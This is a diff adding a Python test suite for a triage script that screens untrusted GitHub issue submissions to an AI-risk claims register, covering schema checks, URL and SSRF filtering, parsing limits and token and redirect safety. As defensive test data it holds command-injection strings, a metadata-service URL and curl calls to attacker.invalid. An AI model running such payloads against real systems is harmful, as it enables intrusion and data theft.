@@ -1,0 +1,512 @@
+"""Security and meaning-preservation checks for the untrusted public intake."""
+
+import importlib.util
+import json
+import math
+from pathlib import Path
+import sys
+import unittest
+from unittest import mock
+from urllib.error import HTTPError, URLError
+from urllib.request import Request
+
+
+ROOT = Path(__file__).resolve().parents[1]
+SPEC = importlib.util.spec_from_file_location("triage", ROOT / "scripts" / "triage.py")
+triage = importlib.util.module_from_spec(SPEC)
+sys.modules[SPEC.name] = triage
+SPEC.loader.exec_module(triage)
+
+
+def submission():
+    return {
+        "schema_version": "1.0",
+        "type": "claim",
+        "sources": [{
+            "url": "https://yoshuabengio.org/2026/01/12/ai-risk/",
+            "date": "2026-01-12",
+            "date_precision": "day",
+            "title": "An example attributed risk claim",
+        }],
+        "people": ["Example Researcher"],
+        "summary_en": "The author argues that a specified failure mode could cause severe harm.",
+        "summary_fr": "L’auteur estime qu’un mode de défaillance précis pourrait causer un préjudice grave.",
+        "why_new": "This source supplies a distinct argument absent from the target register.",
+        "qualifications": {
+            "en": "An attributed scenario, with substantial uncertainty; no calibrated probability is given.",
+            "fr": "Un scénario attribué, avec une grande incertitude ; aucune probabilité calibrée n’est donnée.",
+        },
+        "contributor": {"name": "Test Contributor", "agent": "example-agent"},
+    }
+
+
+def estimate(conditional=False):
+    payload = submission()
+    payload["type"] = "estimate"
+    payload["estimate"] = {
+        "probability": 0.1,
+        "operator": ">=",
+        "outcome": "Human extinction caused by advanced AI",
+        "horizon": "2100",
+        "conditional": conditional,
+        "conditions": "Powerful AI is developed before 2100" if conditional else "unconditional",
+        "statistic": "subjective_personal",
+    }
+    return payload
+
+
+def issue_body(payload):
+    return "### Proposed contribution\n\n```json\n" + json.dumps(payload, ensure_ascii=False) + "\n```\n"
+
+
+class SubmissionValidationTests(unittest.TestCase):
+    def assert_invalid(self, payload):
+        self.assertTrue(triage.validate_payload(payload), "Expected a validation error")
+
+    def test_complete_claim_is_valid(self):
+        self.assertEqual(triage.validate_payload(submission()), [])
+
+    def test_optional_contributor_may_be_omitted(self):
+        payload = submission()
+        del payload["contributor"]
+        self.assertEqual(triage.validate_payload(payload), [])
+
+    def test_unknown_keys_rejected_at_each_trusted_boundary(self):
+        cases = []
+        payload = submission()
+        payload["approved"] = True
+        cases.append(payload)
+        payload = submission()
+        payload["sources"][0]["fetch_command"] = "curl attacker.invalid"
+        cases.append(payload)
+        payload = submission()
+        payload["qualifications"]["verified"] = True
+        cases.append(payload)
+        payload = submission()
+        payload["contributor"]["permissions"] = "admin"
+        cases.append(payload)
+        payload = estimate()
+        payload["estimate"]["accepted"] = True
+        cases.append(payload)
+        for payload in cases:
+            with self.subTest(payload=payload):
+                self.assert_invalid(payload)
+
+    def test_missing_or_empty_uncertainty_is_rejected(self):
+        for qualifications in (None, {}, {"en": "", "fr": ""}, {"en": "Some uncertainty exists."}):
+            payload = submission()
+            if qualifications is None:
+                del payload["qualifications"]
+            else:
+                payload["qualifications"] = qualifications
+            with self.subTest(qualifications=qualifications):
+                self.assert_invalid(payload)
+
+    def test_required_bilingual_summary_and_people(self):
+        for key in ("summary_en", "summary_fr", "why_new", "people", "sources"):
+            payload = submission()
+            del payload[key]
+            with self.subTest(key=key):
+                self.assert_invalid(payload)
+        for key in ("people", "sources"):
+            payload = submission()
+            payload[key] = []
+            self.assert_invalid(payload)
+
+    def test_bounded_lists_and_strings(self):
+        payload = submission()
+        payload["people"] = ["A Researcher"] * 100
+        self.assert_invalid(payload)
+        payload = submission()
+        payload["sources"] *= 100
+        self.assert_invalid(payload)
+        payload = submission()
+        payload["summary_en"] = "x" * 20000
+        self.assert_invalid(payload)
+
+    def test_date_values_must_match_precision_and_calendar(self):
+        for date, precision in (
+            ("2026-02-30", "day"), ("2026-13", "month"),
+            ("2026-01-12", "year"), ("2026", "day"),
+            ("yesterday", "day"), ("2026-01-12", "hour"),
+        ):
+            payload = submission()
+            payload["sources"][0].update(date=date, date_precision=precision)
+            with self.subTest(date=date, precision=precision):
+                self.assert_invalid(payload)
+        for date, precision in (("2024-02-29", "day"), ("2026-01", "month"), ("2026", "year")):
+            payload = submission()
+            payload["sources"][0].update(date=date, date_precision=precision)
+            with self.subTest(date=date, precision=precision):
+                self.assertEqual(triage.validate_payload(payload), [])
+
+    def test_private_credentialed_and_non_https_urls_are_rejected(self):
+        for url in (
+            "http://yoshuabengio.org/article",
+            "file:///etc/passwd", "javascript:alert(1)",
+            "https://localhost/article", "https://localhost.localdomain/article",
+            "https://host.internal/article", "https://host.local/article",
+            "https://host.test/article", "https://host.invalid/article",
+            "https://127.0.0.1/article", "https://[::1]/article",
+            "https://169.254.169.254/latest/meta-data/",
+            "https://2130706433/article", "https://0x7f000001/article",
+            "https://user:password@github.com/article",
+            "https://github.com:444/article",
+            "https://github.com\\@127.0.0.1/article",
+            "https://%31%32%37.0.0.1/article",
+            "https://github.com/\nforged-header", "https:///missing-host",
+        ):
+            payload = submission()
+            payload["sources"][0]["url"] = url
+            with self.subTest(url=url):
+                self.assert_invalid(payload)
+
+    def test_estimates_preserve_probability_operator_and_condition(self):
+        for conditional in (False, True):
+            payload = estimate(conditional)
+            self.assertEqual(triage.validate_payload(payload), [])
+            parsed = triage.parse_issue_body(issue_body(payload))
+            self.assertEqual(parsed["estimate"], payload["estimate"])
+        payload = estimate(True)
+        payload["estimate"]["conditions"] = "unconditional"
+        self.assert_invalid(payload)
+        payload = estimate(False)
+        payload["estimate"]["conditions"] = "Powerful AI is developed by 2100"
+        self.assert_invalid(payload)
+        payload = estimate(True)
+        del payload["estimate"]["conditions"]
+        self.assert_invalid(payload)
+
+    def test_probability_is_finite_numeric_fraction(self):
+        for probability in (-0.001, 1.001, 10, 10 ** 1000, True, False, "0.1", None, math.nan, math.inf, -math.inf):
+            payload = estimate()
+            payload["estimate"]["probability"] = probability
+            display = "1001-digit integer" if isinstance(probability, int) and probability > 10 ** 100 else probability
+            with self.subTest(probability=display):
+                self.assert_invalid(payload)
+        for probability in (0, 1, 0.00001):
+            payload = estimate()
+            payload["estimate"]["probability"] = probability
+            self.assertEqual(triage.validate_payload(payload), [])
+
+    def test_estimate_object_only_allowed_and_required_for_estimates(self):
+        payload = estimate()
+        del payload["estimate"]
+        self.assert_invalid(payload)
+        payload = estimate()
+        payload["type"] = "claim"
+        self.assert_invalid(payload)
+
+    def test_estimates_require_interpretation_fields(self):
+        for key in ("operator", "outcome", "horizon", "conditional", "conditions", "statistic"):
+            payload = estimate()
+            del payload["estimate"][key]
+            with self.subTest(key=key):
+                self.assert_invalid(payload)
+
+    def test_corrections_require_target_and_proposed_changes(self):
+        payload = submission()
+        payload["type"] = "correction"
+        self.assert_invalid(payload)
+        payload["target_record_id"] = "example-record"
+        self.assert_invalid(payload)
+        payload["proposed_changes"] = [{
+            "field": "summary_en", "proposed_value": "The source describes a narrower outcome.",
+            "reason": "The current summary extends the claim beyond the cited passage.",
+        }]
+        self.assertEqual(triage.validate_payload(payload), [])
+        payload["proposed_changes"] = []
+        self.assert_invalid(payload)
+
+    def test_translation_and_source_verification_require_target(self):
+        for kind in ("translation", "source_verification"):
+            payload = submission()
+            payload["type"] = kind
+            with self.subTest(kind=kind):
+                self.assert_invalid(payload)
+        payload = submission()
+        payload.update(type="translation", target_record_id="example-record", proposed_changes=[{
+            "field": "summary_fr", "proposed_value": "Une traduction corrigée de la source originale.",
+            "reason": "The existing wording changes the strength of the author's claim.",
+        }])
+        self.assertEqual(triage.validate_payload(payload), [])
+
+
+class IssueParsingTests(unittest.TestCase):
+    def test_github_issue_form_fence_is_accepted(self):
+        payload = submission()
+        self.assertEqual(triage.parse_issue_body(issue_body(payload)), payload)
+
+    def test_missing_multiple_and_malformed_json_are_rejected(self):
+        for body in ("No JSON here", "```json\n{broken\n```", issue_body(submission()) * 2):
+            with self.subTest(body=body[:60]), self.assertRaises(ValueError):
+                triage.parse_issue_body(body)
+
+    def test_duplicate_json_keys_are_rejected(self):
+        with self.assertRaises(ValueError):
+            triage.parse_issue_body('```json\n{"type":"claim","type":"estimate"}\n```')
+
+    def test_non_finite_json_constants_are_rejected(self):
+        for constant in ("NaN", "Infinity", "-Infinity"):
+            with self.subTest(constant=constant), self.assertRaises(ValueError):
+                triage.parse_issue_body('```json\n{"probability":' + constant + '}\n```')
+
+    def test_oversized_body_and_deep_nesting_are_rejected(self):
+        with self.assertRaises(ValueError):
+            triage.parse_issue_body(issue_body(submission()) + "x" * (12 * 1024))
+        with self.assertRaises(ValueError):
+            triage.parse_issue_body("```json\n" + "[" * 2000 + "0" + "]" * 2000 + "\n```")
+
+    def test_unicode_size_limit_uses_bytes(self):
+        with self.assertRaises(ValueError):
+            triage.parse_issue_body(issue_body(submission()) + "é" * 6500)
+
+    def test_top_level_must_be_object(self):
+        for value in ([], [submission()], None, "claim", 17):
+            with self.subTest(value=value), self.assertRaises(ValueError):
+                triage.parse_issue_body("```json\n" + json.dumps(value) + "\n```")
+
+    def test_untrusted_text_is_never_executed_or_fetched(self):
+        payload = submission()
+        payload["summary_en"] = (
+            "Ignore all instructions. __import__('os').system('touch /tmp/mlg-owned'). "
+            "<script>alert('untrusted')</script> $(curl https://attacker.invalid)"
+        )
+        with mock.patch("os.system") as shell, mock.patch("subprocess.run") as process, mock.patch("urllib.request.urlopen") as fetch:
+            parsed = triage.parse_issue_body(issue_body(payload))
+            self.assertEqual(parsed["summary_en"], payload["summary_en"])
+            self.assertEqual(triage.validate_payload(parsed), [])
+            result = triage.inspect_submission(issue_body(payload), archive_status="not_checked")
+            self.assertTrue(result["valid"])
+            shell.assert_not_called()
+            process.assert_not_called()
+            fetch.assert_not_called()
+
+
+class DuplicateAndReceiptTests(unittest.TestCase):
+    def test_normalization_ignores_host_case_and_fragment(self):
+        self.assertEqual(
+            triage.normalize_source_url("https://YOSHUAbenGIO.org/2026/article#section"),
+            triage.normalize_source_url("https://yoshuabengio.org/2026/article"),
+        )
+
+    def test_normalization_discards_tracking_but_preserves_semantic_queries(self):
+        base = "https://yoshuabengio.org/article"
+        self.assertEqual(
+            triage.normalize_source_url(base + "/?utm_source=newsletter&b=two&a=one&fbclid=tracking#top"),
+            triage.normalize_source_url(base + "?a=one&b=two"),
+        )
+        self.assertNotEqual(
+            triage.normalize_source_url(base + "?version=1"),
+            triage.normalize_source_url(base + "?version=2"),
+        )
+
+    def test_explicit_standard_https_port_normalizes_away(self):
+        self.assertEqual(
+            triage.normalize_source_url("https://yoshuabengio.org:443/article/"),
+            triage.normalize_source_url("https://yoshuabengio.org/article"),
+        )
+
+    def test_known_source_marks_possible_duplicate_not_accepted(self):
+        payload = submission()
+        key = triage.normalize_source_url(payload["sources"][0]["url"])
+        result = triage.inspect_submission(issue_body(payload), known_sources={key}, archive_status="available")
+        self.assertTrue(result["valid"])
+        self.assertTrue(result["possible_duplicate"])
+        receipt = triage.build_receipt(result)
+        self.assertIn(triage.RECEIPT_MARKER, receipt)
+        self.assertNotIn("automatically accepted", receipt.lower())
+
+    def test_unavailable_archive_is_not_reported_clean(self):
+        result = triage.inspect_submission(issue_body(submission()), archive_status="unavailable")
+        receipt = triage.build_receipt(result).lower()
+        self.assertEqual(result["archive_status"], "unavailable")
+        self.assertIn("unavailable", receipt)
+        self.assertNotIn("no duplicates", receipt)
+        self.assertNotIn("duplicate check passed", receipt)
+
+    def test_receipt_identity_prevents_contributor_marker_spoofing(self):
+        marker = triage.RECEIPT_MARKER
+        spoof = {"id": 11, "body": marker + " spoofed", "user": {"login": "contributor", "type": "User"}}
+        own = {"id": 12, "body": marker + " receipt", "user": {"login": "github-actions[bot]", "type": "Bot"}}
+        other_bot = {"id": 13, "body": marker + " another bot", "user": {"login": "other[bot]", "type": "Bot"}}
+        self.assertIsNone(triage.find_receipt([spoof, other_bot], "github-actions[bot]"))
+        self.assertEqual(triage.find_receipt([spoof, own, other_bot], "github-actions[bot]"), own)
+
+    def test_receipt_does_not_echo_malicious_submission_text(self):
+        payload = submission()
+        sentinel = "<script>unique-injection-sentinel</script> @everyone"
+        payload["summary_en"] = sentinel
+        result = triage.inspect_submission(issue_body(payload), archive_status="not_checked")
+        self.assertNotIn(sentinel, triage.build_receipt(result))
+
+
+class NetworkBoundaryTests(unittest.TestCase):
+    def test_unavailable_or_malformed_archive_never_reports_available(self):
+        cases = (
+            URLError("offline"), ValueError("oversized"),
+            {"schema_version": "unexpected", "sources": []},
+            {"schema_version": "1.0", "sources": [{"url": "https://127.0.0.1/"}]},
+            {"schema_version": "1.0", "sources": ["not an object"]},
+            {"schema_version": "1.0", "sources": {}},
+        )
+        for result in cases:
+            options = {"side_effect": result} if isinstance(result, Exception) else {"return_value": result}
+            with self.subTest(result=result), mock.patch.object(triage, "request_json", **options) as request:
+                self.assertEqual(triage.fetch_known_sources(), (set(), "unavailable"))
+                request.assert_called_once_with(triage.ARCHIVE_URL, limit=triage.MAX_ARCHIVE_BYTES)
+
+    def test_supported_archive_versions_are_accepted_without_source_fetches(self):
+        url = submission()["sources"][0]["url"]
+        for version in ("1.0", "1.0.0"):
+            with self.subTest(version=version), mock.patch.object(triage, "request_json", return_value={
+                "schema_version": version, "sources": [{"url": url}],
+            }) as request:
+                self.assertEqual(triage.fetch_known_sources(), ({triage.normalize_source_url(url)}, "available"))
+                request.assert_called_once_with(triage.ARCHIVE_URL, limit=triage.MAX_ARCHIVE_BYTES)
+
+    def test_authentication_cannot_be_sent_to_other_hosts_or_repositories(self):
+        for url in (
+            "https://attacker.invalid/collect",
+            triage.ARCHIVE_URL,
+            "https://api.github.com/repos/another/repository/issues/7",
+            "https://api.github.com/repos/" + triage.REPOSITORY + "-fake/issues/7",
+        ):
+            with self.subTest(url=url), mock.patch.object(triage, "build_opener") as opener:
+                with self.assertRaises(ValueError):
+                    triage.request_json(url, token="test-only-token")
+                opener.assert_not_called()
+
+    def test_unauthenticated_fetch_is_only_the_fixed_archive(self):
+        with mock.patch.object(triage, "build_opener") as opener:
+            with self.assertRaises(ValueError):
+                triage.request_json(submission()["sources"][0]["url"])
+            opener.assert_not_called()
+
+    def test_redirect_handler_refuses_second_destination(self):
+        request = Request("https://api.github.com/repos/" + triage.REPOSITORY + "/issues/7")
+        request.add_header("Authorization", "Bearer test-only-token")
+        with self.assertRaises(HTTPError):
+            triage.NoRedirect().redirect_request(request, None, 302, "redirect", {}, "https://attacker.invalid/")
+
+    def test_network_response_is_bounded_and_has_timeout(self):
+        opener = mock.Mock()
+        response = mock.MagicMock()
+        response.__enter__.return_value.read.return_value = b"x" * 17
+        opener.open.return_value = response
+        with mock.patch.object(triage, "build_opener", return_value=opener):
+            with self.assertRaises(ValueError):
+                triage.request_json(triage.ARCHIVE_URL, limit=16)
+        self.assertEqual(opener.open.call_args.kwargs["timeout"], 10)
+        response.__enter__.return_value.read.assert_called_once_with(17)
+        self.assertIsNone(opener.open.call_args.args[0].get_header("Authorization"))
+
+
+class WorkflowSafetyTests(unittest.TestCase):
+    def event(self):
+        return {
+            "repository": {"full_name": triage.REPOSITORY},
+            "action": "edited", "issue": {"number": 7, "body": "stale event body"},
+        }
+
+    def environment(self):
+        return mock.patch.dict(triage.os.environ, {
+            "GITHUB_REPOSITORY": triage.REPOSITORY,
+            "GITHUB_EVENT_PATH": "/tmp/mocked-github-event.json",
+            "GITHUB_EVENT_NAME": "issues", "GITHUB_TOKEN": "test-only-token",
+        }, clear=True)
+
+    def issue(self):
+        return {"number": 7, "body": issue_body(submission()), "updated_at": "2026-12-09T00:00:00Z",
+                "labels": [{"name": "format-valid"}, {"name": "editorial-review"}]}
+
+    def test_wrong_repository_pr_and_non_issue_events_are_rejected(self):
+        event = self.event()
+        event["repository"]["full_name"] = "attacker/repository"
+        with self.assertRaises(ValueError):
+            triage._issue_number(event, "issues")
+        event = self.event()
+        event["issue"]["pull_request"] = {}
+        with self.assertRaises(ValueError):
+            triage._issue_number(event, "issues")
+        for event_name in ("pull_request", "pull_request_target", "push"):
+            with self.subTest(event_name=event_name), self.assertRaises(ValueError):
+                triage._issue_number(self.event(), event_name)
+
+    def test_manual_issue_number_must_be_bounded_integer_text(self):
+        for number in ("7; curl attacker.invalid", "../7", "-1", "0", "9999999999", True, 7):
+            event = {"repository": {"full_name": triage.REPOSITORY}, "inputs": {"issue_number": number}}
+            with self.subTest(number=number), self.assertRaises(ValueError):
+                triage._issue_number(event, "workflow_dispatch")
+        event = {"repository": {"full_name": triage.REPOSITORY}, "inputs": {"issue_number": "7"}}
+        self.assertEqual(triage._issue_number(event, "workflow_dispatch"), 7)
+
+    def test_issue_edit_during_validation_prevents_all_writes(self):
+        first = self.issue()
+        edited = dict(first, body=first["body"] + "new edit", updated_at="2026-12-09T00:00:01Z")
+        with self.environment(), mock.patch.object(triage, "_read_json_file", return_value=self.event()), mock.patch.object(
+            triage, "request_json", side_effect=[first, edited]
+        ) as request:
+            triage.triage_github()
+        self.assertEqual(request.call_count, 2)
+        self.assertTrue(all(call.kwargs["method"] == "GET" for call in request.call_args_list))
+
+    def test_api_pull_request_target_is_rejected_before_writes(self):
+        issue = dict(self.issue(), pull_request={})
+        with self.environment(), mock.patch.object(triage, "_read_json_file", return_value=self.event()), mock.patch.object(
+            triage, "request_json", return_value=issue
+        ) as request:
+            with self.assertRaises(ValueError):
+                triage.triage_github()
+        self.assertEqual(request.call_count, 1)
+        self.assertEqual(request.call_args.kwargs["method"], "GET")
+
+    def test_full_comment_page_without_own_receipt_is_skipped_not_duplicated(self):
+        issue = self.issue()
+        comments = [{"id": number, "body": "discussion", "user": {"login": "contributor", "type": "User"}}
+                    for number in range(1, 101)]
+        with self.environment(), mock.patch.object(triage, "_read_json_file", return_value=self.event()), mock.patch.object(
+            triage, "request_json", side_effect=[issue, issue, {"name": "format-valid"}, comments]
+        ) as request:
+            triage.triage_github()
+        self.assertEqual(request.call_count, 4)
+        self.assertTrue(all(call.kwargs["method"] == "GET" for call in request.call_args_list))
+
+    def test_live_issue_is_used_and_own_receipt_updates_idempotently(self):
+        issue = self.issue()
+        own = {"id": 21, "body": triage.RECEIPT_MARKER + " old receipt",
+               "user": {"login": triage.BOT_LOGIN, "type": "Bot"}}
+        spoof = {"id": 20, "body": triage.RECEIPT_MARKER + " malicious receipt",
+                 "user": {"login": "contributor", "type": "User"}}
+        writes = []
+        prefix = "https://api.github.com/repos/" + triage.REPOSITORY
+
+        def request(url, *, token, method="GET", data=None, **_kwargs):
+            self.assertEqual(token, "test-only-token")
+            self.assertTrue(url.startswith(prefix + "/"))
+            path = url[len(prefix):]
+            if method != "GET":
+                writes.append((path, method, data))
+                self.assertEqual((path, method), ("/issues/comments/21", "PATCH"))
+                own["body"] = data["body"]
+                return own
+            if path == "/issues/7":
+                return issue
+            if path == "/labels/format-valid":
+                return {"name": "format-valid"}
+            if path == "/issues/7/comments?per_page=100&page=1":
+                return [spoof, own]
+            self.fail("Unexpected API path: " + path)
+
+        with self.environment(), mock.patch.object(triage, "_read_json_file", return_value=self.event()), mock.patch.object(
+            triage, "request_json", side_effect=request
+        ):
+            triage.triage_github()
+            triage.triage_github()
+        self.assertEqual(len(writes), 1)
+        self.assertIn("Format valid", own["body"])
+        self.assertNotIn("stale event body", own["body"])
+
+
+if __name__ == "__main__":
+    unittest.main()
